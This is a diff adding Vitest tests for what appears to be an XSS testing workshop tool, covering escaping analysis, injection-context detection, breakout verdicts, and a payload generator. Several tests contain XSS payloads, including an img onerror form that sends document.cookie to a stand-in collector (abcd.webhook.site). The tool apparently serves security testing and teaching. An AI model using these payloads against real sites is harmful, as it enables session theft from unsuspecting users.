@@ -1,7 +1,7 @@
 import { describe, expect, it } from 'vitest';
 import tool from './xss-workshop';
 import { analyzeEscaping, breakoutChar, detectContexts } from './_xss-contexts';
-import { buildExfil, generatePayloads } from './_xss-payloads';
+import { buildExfil, generatePayloads, inPage } from './_xss-payloads';
 import { resultToText } from '../../core/result-text';
 import type { ToolResult } from '../../core/types';
 
@@ -84,7 +84,62 @@ describe('escaping of the probe after the marker', () => {
   });
 });
 
+// What a page really sends back for the recommended probe '"<> ; the expected answer follows from
+// the HTML parsing rules (checked by loading each page in Chromium with a matching payload).
+describe('verdict on pages as they come back', () => {
+  const verdict = (page: string) => run(page, { mode: 'context', marker: M });
+  const YES = 'you can break out';
+  const NO = 'breakout blocked';
+  const cases: [string, string, string][] = [
+    ['htmlspecialchars in "…"', `<input value="${M}&#039;&quot;&lt;&gt;">`, NO],
+    ['raw in "…"', `<input value="${M}'"<>">`, YES],
+    ['raw, more text after', `<input value="${M}'"<> found" id=q>`, YES],
+    ['no probe: the quote is the page’s', `<input value="${M}">`, 'add it to your probe'],
+    ['quotes stripped', `<input value="${M}<>">`, 'add it to your probe'],
+    ['addslashes in an attribute stops nothing', `<input value="${M}\\'\\"<>">`, YES],
+    ['htmlspecialchars without ENT_QUOTES', `<input value='${M}'&quot;&lt;&gt;'>`, YES],
+    ['escaped text', `<p>${M}'"&lt;&gt;</p>`, NO],
+    ['text, no probe: </p> is the page’s', `<p>${M}</p>`, 'add it to your probe'],
+    ['raw text', `<p>${M}'"<></p>`, YES],
+    ['escaped JS string', `<script>var a='${M}\\'\\"\\x3c\\x3e';</script>`, NO],
+    [
+      'escaped quote but raw < : </script>',
+      `<script>var a='${M}\\'\\"<>';</script>`,
+      `< comes back raw`,
+    ],
+    ['JS string, no probe', `<script>var a='${M}';</script>`, 'add it to your probe'],
+    ['unquoted: escaping < does not help', `<input value=${M}&#039;&quot;&lt;&gt;>`, 'Needs ␠'],
+    ['handler string: entities are decoded', `<a onclick="f('${M}&#039;&quot;&lt;&gt;')">`, YES],
+    ['handler string, no probe', `<a onclick="f('${M}')">`, 'add it to your probe'],
+  ];
+  for (const [name, page, want] of cases) {
+    it(name, () => expect(verdict(page)).toContain(want));
+  }
+
+  it('a javascript: URL needs the start of a URL that is followed', () => {
+    expect(ctx1(`<a href="${M}">`).context).toBe('url');
+    expect(ctx1(`<a href="/go?u=${M}">`).context).toBe('attr-double');
+    expect(ctx1(`<img src='${M}'>`).context).toBe('attr-single');
+    expect(ctx1(`<iframe src=${M}>`).context).toBe('url');
+  });
+});
+
 describe('payload generator', () => {
+  it('the sandbox buttons open the sandbox, with the payload in its context', () => {
+    for (const o of [
+      { mode: 'payloads', context: 'js-string-double', marker: M },
+      { mode: 'exfil', collector: 'https://abcd.webhook.site' },
+    ]) {
+      const blocks = tool.run('x', o as never) as ToolResult;
+      const actions = blocks.flatMap((b) => (b.type === 'actions' ? b.actions : []));
+      expect(actions.map((a) => a.options)).toEqual([{ mode: 'sandbox' }]);
+      expect(actions[0]!.open!.text).toContain('<script>');
+    }
+    expect(inPage('js-string-double', '";alert(1);"')).toBe(
+      '<script>var x="";alert(1);"";</script>',
+    );
+  });
+
   it('double-quoted attribute payloads break out with a quote and add a handler', () => {
     const p = generatePayloads('attr-double');
     expect(p.some((x) => x.payload.startsWith('"'))).toBe(true);
@@ -116,6 +171,14 @@ describe('exfil builder', () => {
       expect(f.payload).toContain('https://abcd.webhook.site');
       expect(f.payload).toContain('document.cookie');
     }
+  });
+  it('the onerror form stays inside its attribute and sends once', () => {
+    const p = buildExfil('https://abcd.webhook.site').find((f) => f.form === 'imgOnerror')!.payload;
+    const handler = /^<img src=x onerror="([^"]*)">$/.exec(p)![1]!;
+    // Run it as the browser would, on a stand-in image.
+    const img = { src: 'x', onerror: () => undefined };
+    new Function('document', handler).call(img, { cookie: 'a=1; b' });
+    expect(img).toEqual({ src: 'https://abcd.webhook.site?c=a%3D1%3B%20b', onerror: null });
   });
   it('uses & when the URL already has a query string', () => {
     const img = buildExfil('https://host.example/log?id=1').find((f) => f.form === 'imgScript')!;
